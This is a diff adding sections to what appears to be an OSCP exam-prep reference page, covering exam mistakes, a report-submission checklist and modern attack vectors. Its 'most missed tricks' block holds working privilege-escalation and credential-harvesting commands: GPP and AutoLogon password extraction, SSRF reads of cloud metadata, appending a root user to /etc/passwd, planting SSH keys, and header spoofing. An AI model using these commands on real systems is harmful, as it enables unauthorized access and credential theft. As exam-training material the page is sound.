+
+MENTAL MISTAKES:
+  ✗ Spending past the 20–30 minute/two-test evidence gate with no new fact
+  ✗ Not taking breaks — brain fog is real after 4+ hours
+  ✗ Tunnel vision — fixating on one service when others need attention
+  ✗ Not re-reading nmap results when stuck
+  ✗ Assuming a port is unimportant because it's non-standard
+  ✗ Not sleeping the night before the exam
+  ✗ Panicking — everything has a solution, breathe and enumerate
+
+SETUP MISTAKES:
+  ✗ Not setting LHOST to tun0 IP (using eth0 instead)
+  ✗ Forgetting to start a listener before sending exploit
+  ✗ Shells timing out because listener wasn't ready
+  ✗ File transfer failing because HTTP server not started
+  ✗ Using wrong architecture payload (x86 vs x64)
+  ✗ VPN disconnecting — check connectivity regularly
+
+BOF reference only — not exam-critical: the standalone BOF machine was removed Nov 2024, so BOF is reference only, not a guaranteed target. (Shellcode details such as EXITFUNC=thread belong to that reference, not to this mistakes list.)
+</code></pre>
+</details>
+<details id="ref-20-5-pre-submission-checklist">
+<summary>✅ 20.5 Pre-Submission Checklist</summary>
+<p>Tick these in the Submission Gate — this list is the reading copy. <button class="btn" type="button" onclick="switchView('submissionView')">Open Submission Gate →</button></p>
+<pre class="ref-code"><code>BEFORE ENDING EXAM:
+[ ] All accessible flags captured (both local.txt and proof.txt)
+[ ] Control-panel objectives and points verified (scaled scoring — raw total is not a pass guarantee)
+[ ] All flags submitted in control panel
+[ ] Official proof screenshot for EVERY earned flag:
+      ✓ flag contents shown from ORIGINAL location using cat/type in an INTERACTIVE shell
+      ✓ target IP visible in SAME screenshot using ip addr/ifconfig/ipconfig
+      + hostname / whoami/id may be included as useful extra context
+[ ] Exact reproduction steps documented while every shell/path is fresh
+[ ] Exploit code saved (for report)
+[ ] All tool outputs saved (nmap, gobuster, etc.)
+[ ] Shell history saved:
+      history &gt; ~/oscp/TARGET_IP/shell_history.txt
+[ ] Note exact versions of vulnerable services
+[ ] Note exact CVEs / exploit names used
+[ ] Document ALL credentials found
+
+REPORT SUBMISSION:
+[ ] AI/LLM chatbots remain PROHIBITED during reporting
+[ ] Use official OSCP report template or an equally structured professional template
+[ ] Include all required proof screenshots
+[ ] Every compromise must be reproducible step-by-step
+[ ] Target sections, IPs and report order checked against the control panel
+    (OffSec grades/values machines in the order documented)
+[ ] Unmodified public exploit: include its URL; do not dump pages of unchanged code
+[ ] Modified exploit: include modified code + original URL + highlighted changes/explanation
+[ ] PDF filename: OSCP-OS-&lt;your-exam-ID-from-the-control-panel&gt;-Exam-Report.pdf
+[ ] Archive to: OSCP-OS-&lt;your-exam-ID-from-the-control-panel&gt;-Exam-Report.7z (NO password)
+[ ] Create the .7z on Kali; archive contains only the final PDF; max upload size 200 MB
+[ ] Visually reopen/review the final exported PDF for formatting errors
+[ ] Upload within 24 hours at upload.offsec.com
+[ ] Compare the displayed upload MD5 with your local `md5sum`
+[ ] Click the final Submit File button
+[ ] Keep submission confirmation
+</code></pre>
+</details>
+<hr/>
+<details id="ref-2026-additions-easy-to-miss-modern-vectors">
+<summary>🔥 2026 ADDITIONS --- EASY-TO-MISS MODERN VECTORS</summary>
+<pre class="ref-code"><code class="language-text">[ ] Exact distro package revision, not just upstream version
+[ ] systemd timers, not only cron
+[ ] D-Bus / Polkit / PackageKit
+[ ] snapd / snap-confine
+[ ] AppArmor / SELinux state
+[ ] Docker socket
+[ ] LXC/LXD group membership
+[ ] UNIX sockets — ss -x / ls -la /run/*.sock
+[ ] Named pipes — dir \\.\pipe\
+[ ] DPAPI
+[ ] Windows LAPS
+[ ] gMSA
+[ ] Shadow Credentials
+[ ] AD CS ESC1–ESC17
+[ ] RBCD / delegation attributes
+[ ] GPO ACLs
+[ ] Certificate mapping
+[ ] Internal DNS after pivot
+[ ] New routes after pivot
+[ ] Exact Windows build + installed drivers
+[ ] Exact kernel config + package backports
+[ ] CVE prerequisites before PoC
+</code></pre>
+<h3>The "New Credential" Rule</h3>
+<p>Every time you find a credential:</p>
+<pre class="ref-code"><code class="language-text">IDENTIFY TYPE
+   ↓
+IDENTIFY OWNER
+   ↓
+TEST ALL RELEVANT SERVICES
+   ↓
+CHECK GROUPS / ACLs
+   ↓
+CHECK AD RELATIONSHIPS
+   ↓
+CHECK LAPS / gMSA / CERTIFICATE OPTIONS
+</code></pre>
+<h3>The "New Host" Rule</h3>
+<p>Every time a new hostname/IP appears:</p>
+<pre class="ref-code"><code class="language-text">ADD TO HOSTS/DNS NOTES
+   ↓
+PORT SCAN
+   ↓
+SERVICE ENUM
+   ↓
+COMPARE WITH EXISTING CREDENTIALS
+   ↓
+CHECK TRUST / AD RELATIONSHIPS
+</code></pre>
+</details>
+<h2 id="ref-bonus-most-missed-tricks">🔥 MOST MISSED TRICKS</h2>
+<details id="ref-tricks-most-people-forget">
+<summary>💎 Tricks Most People Forget</summary>
+<pre class="ref-code"><code class="language-bash"># ── ALWAYS CHECK THESE (commonly missed) ──
+
+# Credential reuse — ONE justified host/service first
+# Record provenance and check lockout policy first. Authentication != authorization.
+nxc smb   $IP -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN"
+nxc winrm $IP -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN"
+# Expand only after reachability/service evidence or Credential Debt says it is worth testing.
+# Local account only: omit -d and add --local-auth.
+
+# /etc/crontab AND /var/spool/cron/crontabs — different locations!
+cat /etc/crontab /etc/cron.d/* /var/spool/cron/crontabs/* 2&gt;/dev/null | grep -v "^#"
+
+# Internal web apps (common in OSCP):
+ss -tulnp | grep ":8"   # Any 8xxx port?
+curl http://127.0.0.1:8080  # Try it directly
+ssh -L 8080:127.0.0.1:8080 user@$IP  # Forward to see it from Kali
+
+# .bash_history is GOLD — always read it:
+cat ~/.bash_history 2&gt;/dev/null
+cat /home/*/.bash_history 2&gt;/dev/null | sort -u
+
+# Check /var/backups/ and /opt/:
+ls -laR /var/backups/ 2&gt;/dev/null
+ls -laR /opt/ 2&gt;/dev/null
+
+# Config files usually have DB creds — check web root:
+find /var/www -name "*.php" -exec grep -l "password\|DB_PASS\|db_pass" {} \;
+
+# SUID find exploit (super common, always missed):
+find / -perm -4000 -type f 2&gt;/dev/null | while read -r f; do
+  echo "=== $f ===" &amp;&amp; strings $f | grep -v "/" | head -5
+done
+
+# NFS no_root_squash (check EVERY time NFS is open):
+showmount -e $IP
+cat /etc/exports 2&gt;/dev/null | grep -i "no_root_squash"
+
+# Writable cron scripts (use pspy to watch, then check permissions):
+# pspy is NOT on the target — transfer it first via the §15 method, then:
+chmod +x pspy64   # if this errors the transfer did not happen
+./pspy64 -pf -i 1000 | tee /tmp/pspy.log &amp;
+sleep 60
+grep -E 'root|UID=0' /tmp/pspy.log | grep -v pspy
+
+# MySQL file write requires:
+# - FILE privilege (check: SHOW GRANTS)
+# - secure_file_priv = '' (check: SHOW variables LIKE 'secure_file_priv')
+# - Write access to target path
+mysql -u root -p -e "SHOW variables LIKE 'secure_file_priv';"
+
+# GPP passwords in SYSVOL (if you have any domain user creds):
+nxc smb $DC -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" -M gpp_password
+nxc smb $DC -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" -M gpp_autologin
+# Manual:
+smbclient "//$DC/SYSVOL" -U "$DOMAIN/$AUTH_USER"   # password prompt
+# find Groups.xml and decrypt with: gpp-decrypt "HASH"
+
+# Unattended install files (Windows — forgotten by admins):
+dir /s /b C:\Windows\Panther\Unattend*.xml 2&gt;nul
+dir /s /b C:\Windows\system32\sysprep\sysprep*.xml 2&gt;nul
+
+# AutoLogon credentials in registry (jackpot when it exists):
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultUserName
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultPassword
+
+# SSRF to read cloud metadata (check in web apps):
+# TEST 1 — IMDSv1 GET first (works where IMDSv1 is still enabled; if it 401s, the host is IMDSv2-only):
+curl -s "http://TARGET/fetch?url=http://169.254.169.254/latest/meta-data/"
+# TEST 2 — IMDSv2 token flow ONLY if the SSRF forwards custom headers (rare — test explicitly):
+#    curl -s -X PUT "http://TARGET/fetch?url=http://169.254.169.254/latest/api/token" -H "X-aws-ec2-metadata-token-ttl-seconds: 21600"
+#    (if the app does not forward the header, the token flow cannot be relayed — the IMDSv1 GET above was the test that could work.)
+# Use the token:
+#    curl -s "http://TARGET/fetch?url=http://169.254.169.254/latest/meta-data/" -H "X-aws-ec2-metadata-token: $TOKEN"
+curl -s "http://TARGET/fetch?url=file:///etc/passwd"
+
+# /etc/passwd writable — snapshot and plan rollback before changing it:
+ls -la /etc/passwd
+stat /etc/passwd
+# If world-writable and this is the selected proven path:
+cp -- /etc/passwd /tmp/passwd.oscp.bak
+stat -c 'owner=%u group=%g mode=%a' /etc/passwd | tee /tmp/passwd.oscp.meta
+# Copy BOTH files to Kali (per-target loot/) NOW — /tmp on the target is cleaned on reboot; verify BEFORE appending: cat /tmp/passwd.oscp.meta   # must show owner=… group=… mode=…
+PASSWD_HASH=$(openssl passwd -6 'TEMP_STRONG_VALUE')
+printf 'examops:%s:0:0:root:/root:/bin/bash\n' "$PASSWD_HASH" &gt;&gt; /etc/passwd
+su examops
+# Exact rollback from the root shell:
+. /tmp/passwd.oscp.meta   # if the file is missing, STOP and restore the Kali copies first — do not run chown/chmod with empty $owner/$mode
+cp -- /tmp/passwd.oscp.bak /etc/passwd
+chown "$owner:$group" /etc/passwd
+chmod "$mode" /etc/passwd
+
+# SSH authorized_keys — preserve the exact original first:
+ssh-keygen -f /tmp/key -N ""
+cp -a /home/user/.ssh/authorized_keys /tmp/authorized_keys.oscp.bak
+# Copy the backup to Kali (per-target loot/) BEFORE appending — a target reboot or /tmp clean wipes the only rollback copy.
+cat /tmp/key.pub &gt;&gt; /home/user/.ssh/authorized_keys
+ssh -i /tmp/key user@$IP
+# Exact rollback from the privileged shell:
+cp -a /tmp/authorized_keys.oscp.bak /home/user/.ssh/authorized_keys
+
+# LinPEAS colors are triage hints, not proof of exploitability.
+# Rank findings by privileged actor + controllable input + trigger + exact prerequisites.
+# Validate one primitive manually before changing the target.
+
+# MySQL UDF privesc (if MySQL running as root + have FILE priv):
+searchsploit mysql udf
+# Download raptor_udf2.c, compile, upload, create function → OS command exec
+
+# PHP disable_functions bypass (if you get a PHP shell but can't exec):
+# Try: system, exec, passthru, shell_exec, popen, proc_open
+# If all disabled → try: mail(), dl(), pcntl_exec()
+# Or use Chankro bypass
+
+# If stuck on Windows privesc — check scheduled tasks binary paths:
+schtasks /query /fo LIST /v | findstr /i "task to run\|run as"
+# Then check if that binary is writable
+icacls "C:\path\to\task_binary.exe"
+
+# Firewall bypass : 
+X-Originating-IP: 127.0.0.1 or 127.1
+X-Forwarded-For: 127.0.0.1
+X-Remote-IP: 127.0.0.1
+X-Remote-Addr: 127.0.0.1
+</code></pre>
+</details>
+<details id="ref-final-oscp-wisdom">
+<summary>🎓 Final OSCP Wisdom</summary>
+<pre class="ref-code"><code>MINDSET SHIFTS THAT MAKE PEOPLE PASS:
+
+1. ENUMERATION IS THE EXPLOIT
+   "The finding is in the nmap output — I just haven't read it carefully enough"
+   Go back to basics when stuck. Re-read everything.
+
+2. EVERY CREDENTIAL CHANGES THE ATTACK SURFACE
+   Record provenance and test appropriate exposed in-scope services with lockout awareness
+   Separate successful authentication from authorization and remote-admin access
+
+3. DEFAULT CREDENTIALS ARE A CONTROLLED TEST
+   Try one evidence-based vendor/application default only where scope and lockout risk permit
+   Do not blindly spray guesses across every service
+
+4. THE EVIDENCE GATE
+   After 20–30 minutes or two failed decisive tests with no new evidence:
+   Park the hypothesis, record its return condition, and rotate
+
+5. FUNDAMENTALS BEAT NOVELTY
+   Prefer confirmed services, credentials, source/configuration and writable privileged paths
+   An exact prerequisite match is stronger than a new or exotic CVE
+
+6. DOCUMENTATION WINS OR LOSES POINTS
+   A well-documented partial compromise can score points.
+   An undocumented full compromise might not.
+   Screenshot. Notes. Commands. Constantly.
+
+7. RESET WITH EVIDENCE
+   When stuck, re-read output, state the hypothesis and run one decisive validation
+   Do not substitute random activity for enumeration or proof
+
+8. PHYSICAL CONDITION MATTERS
+   Sleep. Water. Movement. Breaks.
+   Your brain on hour 16 is significantly worse than hour 4.
+   Build breaks into your plan before you need them.
+
+GOOD LUCK. YOU'VE GOT THIS.
+</code></pre>
+</details>
+<hr/>
+<h2 id="ref-2026-maintenance-primary-references">📚 2026 MAINTENANCE &amp; PRIMARY REFERENCES</h2>
+<h3 id="ref-current-oscp-exam-rules">Current OSCP+ Exam Rules</h3>
+<ul>
+<li>OSCP+ Exam Guide: <a data-pre-exam-only href="https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide" target="_blank" rel="noopener noreferrer" title="OffSec guide — check live before submitting">https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide ↗</a></li>
+<li>OSCP+ Exam FAQ: <a data-pre-exam-only href="https://help.offsec.com/hc/en-us/articles/4412170923924-OSCP-Exam-FAQ" target="_blank" rel="noopener noreferrer" title="OffSec guide — check live before submitting">https://help.offsec.com/hc/en-us/articles/4412170923924-OSCP-Exam-FAQ ↗</a></li>
+<li>OSCP+ Body of Knowledge: <a data-pre-exam-only href="https://help.offsec.com/hc/en-us/articles/38543335188756-OSCP-Body-of-knowledge" target="_blank" rel="noopener noreferrer" title="OffSec guide — check live before submitting">https://help.offsec.com/hc/en-us/articles/38543335188756-OSCP-Body-of-knowledge ↗</a></li>
+<li>Authoritative References List — OSCP+: <a data-pre-exam-only href="https://help.offsec.com/hc/en-us/articles/37192004980628-Authoritative-References-List-OSCP" target="_blank" rel="noopener noreferrer" title="OffSec guide — check live before submitting">https://help.offsec.com/hc/en-us/articles/37192004980628-Authoritative-References-List-OSCP ↗</a></li>
+<li>AI Usage Policy (page updated 01 Jul 2026): <a data-pre-exam-only href="https://help.offsec.com/hc/en-us/articles/35549468971156-AI-Usage-Policy-in-OffSec-Exams" target="_blank" rel="noopener noreferrer" title="OffSec guide — check live before submitting">https://help.offsec.com/hc/en-us/articles/35549468971156-AI-Usage-Policy-in-OffSec-Exams ↗</a></li>
+<li>OSCP Candidate Handbook (page updated 31 Jul 2026): <a data-pre-exam-only href="https://help.offsec.com/hc/en-us/articles/40393367449108-OSCP-Candidate-Handbook" target="_blank" rel="noopener noreferrer" title="OffSec guide — check live before submitting">https://help.offsec.com/hc/en-us/articles/40393367449108-OSCP-Candidate-Handbook ↗</a></li>
+<li>OSCP Reporting Requirements (page updated 06 Aug 2026): <a data-pre-exam-only href="https://help.offsec.com/hc/en-us/articles/360046787731-OSCP-Reporting-Requirements" target="_blank" rel="noopener noreferrer" title="OffSec guide — check live before submitting">https://help.offsec.com/hc/en-us/articles/360046787731-OSCP-Reporting-Requirements ↗</a></li>
+</ul>
+<p><strong>Rule snapshot verified 24 Sep 2026.</strong> Re-check the official guide, FAQ and AI policy immediately before your exam. If these notes conflict with OffSec's current pages or your control-panel instructions, those current sources win.</p>
+<h3 id="ref-2026-passer-feedback-synthesis">2026 Passer Feedback Synthesis — Anecdotal, Not Authority</h3>
+<p>Experience reports informed V32; they are <strong>not exam rules</strong>.</p>
+<ul>
+<li><strong>Sep 2026 — 100/100:</strong> port discovery before targeted fingerprinting; service-oriented notes.</li>
+<li><strong>Jul 2026 — 90/100:</strong> not reading tool output carefully cost hours.</li>
+<li><strong>Mar 2026 — retake pass:</strong> pivot failure had stalled AD lateral movement; retake drilled repeatable pivot recipes.</li>
+<li><strong>Apr 2026 — 80/100:</strong> remaining access time used to organize notes/screenshots rather than chase another box.</li>
+<li><strong>Aug/Sep 2026 passes:</strong> repeatable methodology, Ligolo/NetExec/BloodHound, breaks and concise notes repeatedly mattered more than exotic tricks.</li>
+</ul>
+<p><strong>V32 result:</strong> two-pass scanning, output triage, pivot proof ladder, rights-gated extraction, concise live notes and stronger evidence audits.</p>
+<h3 id="ref-vulnerability-intelligence">Vulnerability Intelligence</h3>
+<ul>
+<li>NVD: <a data-pre-exam-only href="https://nvd.nist.gov/" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/ ↗</a></li>
+<li>Microsoft Security Response Center: <a data-pre-exam-only href="https://msrc.microsoft.com/" target="_blank" rel="noopener noreferrer">https://msrc.microsoft.com/ ↗</a></li>
+<li>Ubuntu Security Notices: <a data-pre-exam-only href="https://ubuntu.com/security/notices" target="_blank" rel="noopener noreferrer">https://ubuntu.com/security/notices ↗</a></li>
+<li>Debian Security Tracker: <a data-pre-exam-only href="https://security-tracker.debian.org/" target="_blank" rel="noopener noreferrer">https://security-tracker.debian.org/ ↗</a></li>
+<li>Exploit-DB: <a data-pre-exam-only href="https://www.exploit-db.com/" target="_blank" rel="noopener noreferrer">https://www.exploit-db.com/ ↗</a></li>
+</ul>
+<h3 id="ref-privesc-references">PrivEsc References</h3>
+<ul>
+<li>GTFOBins: <a data-pre-exam-only href="https://gtfobins.github.io/" target="_blank" rel="noopener noreferrer">https://gtfobins.github.io/ ↗</a></li>
+<li>LOLBAS: <a data-pre-exam-only href="https://lolbas-project.github.io/" target="_blank" rel="noopener noreferrer">https://lolbas-project.github.io/ ↗</a></li>
+<li>HackTricks: <a data-pre-exam-only href="https://book.hacktricks.wiki/" target="_blank" rel="noopener noreferrer">https://book.hacktricks.wiki/ ↗</a></li>
+</ul>
+<h3 id="ref-ad-modern-tooling">AD / Modern Tooling</h3>
+<ul>
+<li>NetExec 1.5.1 release/security fix: <a data-pre-exam-only href="https://github.com/Pennyw0rth/NetExec/releases/tag/v1.5.1" target="_blank" rel="noopener noreferrer">https://github.com/Pennyw0rth/NetExec/releases/tag/v1.5.1 ↗</a></li>
+<li>NetExec credential/result semantics ([+] and protocol-specific Pwn3d!): <a data-pre-exam-only href="https://github.com/Pennyw0rth/NetExec-Wiki/blob/main/getting-started/using-credentials.md" target="_blank" rel="noopener noreferrer">https://github.com/Pennyw0rth/NetExec-Wiki/blob/main/getting-started/using-credentials.md ↗</a></li>
+<li>NetExec local auth: <a data-pre-exam-only href="https://github.com/Pennyw0rth/NetExec-Wiki/blob/main/smb-protocol/authentication/checking-credentials-local.md" target="_blank" rel="noopener noreferrer">https://github.com/Pennyw0rth/NetExec-Wiki/blob/main/smb-protocol/authentication/checking-credentials-local.md ↗</a></li>
+<li>NetExec Kerberos cache: <a data-pre-exam-only href="https://github.com/Pennyw0rth/NetExec-Wiki/blob/main/getting-started/using-kerberos.md" target="_blank" rel="noopener noreferrer">https://github.com/Pennyw0rth/NetExec-Wiki/blob/main/getting-started/using-kerberos.md ↗</a></li>
+<li>NetExec certificate auth: <a data-pre-exam-only href="https://github.com/Pennyw0rth/NetExec-Wiki/blob/main/getting-started/using-certificates.md" target="_blank" rel="noopener noreferrer">https://github.com/Pennyw0rth/NetExec-Wiki/blob/main/getting-started/using-certificates.md ↗</a></li>
+<li>Microsoft PowerShell remoting security (authentication and authorization context): <a data-pre-exam-only href="https://learn.microsoft.com/en-us/powershell/scripting/security/remoting/winrm-security?view=powershell-7.6" target="_blank" rel="noopener noreferrer">https://learn.microsoft.com/en-us/powershell/scripting/security/remoting/winrm-security?view=powershell-7.6 ↗</a></li>
+<li>Certipy releases (5.1.0 stable snapshot): <a data-pre-exam-only href="https://github.com/ly4k/Certipy/releases" target="_blank" rel="noopener noreferrer">https://github.com/ly4k/Certipy/releases ↗</a></li>
+<li>BloodHound/Kali package state (checked 24 Sep 2026): <a data-pre-exam-only href="https://pkg.kali.org/pkg/bloodhound/news/" target="_blank" rel="noopener noreferrer">https://pkg.kali.org/pkg/bloodhound/news/ ↗</a></li>
+<li>Impacket 0.13.1 release/changelog: <a data-pre-exam-only href="https://github.com/fortra/impacket/releases/tag/impacket_0_13_1" target="_blank" rel="noopener noreferrer">https://github.com/fortra/impacket/releases/tag/impacket_0_13_1 ↗</a></li>
+<li>PayloadsAllTheThings:
+<a data-pre-exam-only href="https://github.com/swisskyrepo/PayloadsAllTheThings" target="_blank" rel="noopener noreferrer">https://github.com/swisskyrepo/PayloadsAllTheThings ↗</a></li>
+</ul>
+<h3 id="ref-cve-entry-standard">CVE Entry Standard</h3>
+<p>When adding a future CVE, record:</p>
+<pre class="ref-code"><code class="language-text">CVE
+Component
+Affected versions/builds
+Local/remote
+Required privileges
+Required configuration
+Exploit prerequisites
+Public PoC
+Reliability
+Detection method
+Primary reference
+</code></pre>
+<blockquote>
+<p><strong>Maintenance principle:</strong> new does not automatically mean useful. Add
+CVEs that improve target identification, validation, or a realistic
+OSCP attack path.</p>
+</blockquote>
